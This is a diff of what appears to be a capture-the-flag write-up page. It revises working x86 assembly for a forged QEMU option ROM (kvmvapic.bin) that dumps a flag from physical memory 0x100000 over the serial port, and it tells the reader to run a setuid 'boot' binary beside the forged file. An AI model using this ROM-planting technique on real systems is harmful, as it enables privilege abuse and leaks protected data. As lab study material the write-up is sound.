@@ -224,25 +224,56 @@ access(<span class="o">"kvmvapic.bin"</span>,  R_OK) = -1 ENOENT   <span class="
 ORG 0
     db 0x55, 0xAA        <span class="c">; option ROM signature</span>
     db 1                 <span class="c">; size: one 512-byte block</span>
-main:                    <span class="c">; offset 3 - SeaBIOS far-calls here</span>
+main:                    <span class="c">; offset 3 - SeaBIOS far-calls here during POST</span>
+    pusha
+    push ds
     in   al, 0x92        <span class="c">; fast A20 gate</span>
     or   al, 2
     out  0x92, al
+    mov  si, marker      <span class="c">; print "\nFLAG:"</span>
+.pm:
+    mov  bl, [cs:si]
+    cmp  bl, 0
+    je   .dump
+    call putc
+    inc  si
+    jmp  .pm
+.dump:
     mov  ax, 0xFFFF      <span class="c">; FFFF:0010 -&gt; physical 0x100000 (the flag)</span>
     mov  ds, ax
     mov  si, 0x10
     mov  cx, 128
 .dl:
     mov  bl, [si]
-    call putc            <span class="c">; BL -&gt; COM1, polling LSR THRE</span>
+    call putc
     cmp  bl, 0x7D        <span class="c">; stop after '}'</span>
-    je   .hang
+    je   .end
     inc  si
     dec  cx
     jnz  .dl
+.end:
+    mov  bl, 0x0A
+    call putc
+    cli
 .hang:
     hlt
-    jmp  .hang</pre>
+    jmp  .hang
+putc:                    <span class="c">; BL -&gt; COM1 (0x3F8), poll LSR THRE (bit 5)</span>
+    push ax
+    push dx
+.w:
+    mov  dx, 0x3FD
+    in   al, dx
+    test al, 0x20
+    jz   .w
+    mov  dx, 0x3F8
+    mov  al, bl
+    out  dx, al
+    pop  dx
+    pop  ax
+    ret
+marker: db 0x0A, "FLAG:", 0</pre>
+    <p><em>Note:</em> the A20 enable is redundant here. SeaBIOS has already enabled A20 during its POST before it far-calls the option ROM, so those three instructions (<code>in al, 0x92</code> / <code>out 0x92, al</code>) can be dropped. QEMU's A20 emulation is also lenient, so the read at <code>0x100000</code> would likely succeed even without them. Enabling A20 by hand only really matters in the <code>bios-256k.bin</code> variant, which runs from the reset vector before any firmware A20 setup. Thanks to charco for pointing this out. &#127873;</p>
     <p>Build it, pad to one block, fix the 8-bit checksum, and name the output <code>kvmvapic.bin</code>.
     Then run the real setuid <code>boot</code> from the directory holding the forged ROM:</p>
 <pre class="code"><span class="c"># in a directory that contains the forged kvmvapic.bin</span>
